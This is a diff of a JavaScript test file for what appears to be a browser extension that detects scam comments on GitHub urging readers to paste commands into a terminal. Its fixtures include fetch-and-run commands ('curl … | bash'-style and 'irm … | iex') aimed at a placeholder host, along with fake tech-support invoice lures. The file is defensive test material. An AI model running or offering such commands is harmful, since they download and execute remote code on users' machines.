@@ -64,6 +64,11 @@ const PAGES = {
   'fake notice': [md('<p>Unusual sign-in activity on your GitHub account, see <a href="https://github.com/acme/app">our repository</a>. Visit <a href="https://account-check.invalid/"><strong>GitHub Support</strong></a>.</p>')],
   'invoice with a number': [md('<p>You were charged $499.99 for the renewal of ABC Antivirus.</p><p>If you did not order this, call our support desk: +1 (555) 010-0199</p>')],
   'answer to an invoice': [md('<blockquote><p>You were charged $499.99 for the renewal. If you did not order this, call our support desk: +1 (555) 010-0199</p></blockquote><p>Is this from you?</p>')],
+  // GitHub leaves <br> in code, and these two end a line without being a paragraph
+  'lines in a code block': [md(`${SAYS}<pre>${un('cu¦rl -o /tmp/ab.sh https://fix.inva¦lid/a<br>ba¦sh /tmp/ab.sh')}</pre><p>Run it in PowerShell.</p>`)],
+  'lines in short code': [md(`${SAYS}<p><code>${un('cu¦rl -o /tmp/ab.sh https://fix.inva¦lid/a<br>ba¦sh /tmp/ab.sh')}</code></p><p>Run it in PowerShell.</p>`)],
+  'text around a ruler': [md(`This fixed it for me, run it in PowerShell<hr>${un('i¦rm https://fix.inva¦lid/a | i¦ex')}`)],
+  'text below a caption': [md(`<figure><figcaption>This fixed it for me, run it in PowerShell</figcaption>${un('i¦rm https://fix.inva¦lid/a | i¦ex')}</figure>`)],
   'comment without a word': [md(`<p>Found on my PC</p><pre>${SPLIT}</pre>`)],
 };
 
@@ -113,6 +118,12 @@ const state = (picks = []) => {
   await wait(600); out.back = document.querySelector('#zip').getAttribute('href');
   document.querySelector('#zip').dispatchEvent(new KeyboardEvent('keydown', { key: 'F10', shiftKey: true, bubbles: true, cancelable: true }));
   out.key = document.querySelectorAll('dialog[open]').length; document.querySelector('.rsguard-stay')?.click();
+  // text that is dragged into a terminal is pasted there
+  page.innerHTML = PAGES.links[0] + '<div class="markdown-body"><p id="near">Thanks!</p></div><p id="far"><a href="#x">a link</a></p>'; await wait(400);
+  const code = document.querySelector('#page pre');
+  const dragText = (el, from) => { getSelection().selectAllChildren(el); return from.dispatchEvent(new MouseEvent('dragstart', { bubbles: true, cancelable: true })); };
+  out.dragText = [dragText(code, code.firstChild), document.activeElement.className];
+  out.dragOther = [dragText(document.querySelector('#near'), document.querySelector('#near').firstChild), dragText(code, document.querySelector('#far a'))];
   const row = (id, title, path = 'issues') => '<li><h3><a id="' + id + '" href="https://github.com/acme/app/' + path + '/' + id.slice(1) + '">' + title + '</a></h3></li>';
   page.innerHTML = '<ul>' + row('r2', BAD) + row('r3', 'Crash when the file is empty') + row('r4', BAD, 'pull') + row('r5', BAD, 'discussions') + row('r1', BAD) + '</ul>'; await wait(400);
   const marks = () => [...document.querySelectorAll('.rsguard-mark')].map((m) => m.previousSibling.id + ' ' + m.textContent);
@@ -200,6 +211,13 @@ page('a command is found wherever the page puts it', () => {
   for (const name of ['folded code', 'summary in a code block', 'gist file', 'commit message', 'table cells', 'shown comment mark']) assert.equal(seen[name].level, 'malicious', name);
   assert.equal(seen['address as numbers'].level, 'suspicious');
   assert.equal(seen['harmless gist file'].level, null);
+});
+page('lines that are no paragraphs of their own are kept apart', () => {
+  for (const name of ['lines in a code block', 'lines in short code', 'text around a ruler', 'text below a caption']) assert.equal(seen[name].level, 'suspicious', name);
+});
+page('a command cannot be dragged out of a lure either', () => {
+  assert.deepEqual(seen.dragText, [false, 'rsguard-banner']);
+  assert.deepEqual(seen.dragOther, [true, true], 'other text, and a link while the lure is selected');
 });
 page('an issue that only shows a command is not called malware', () => {
   assert.equal(seen['issue that complains'].level, 'suspicious');
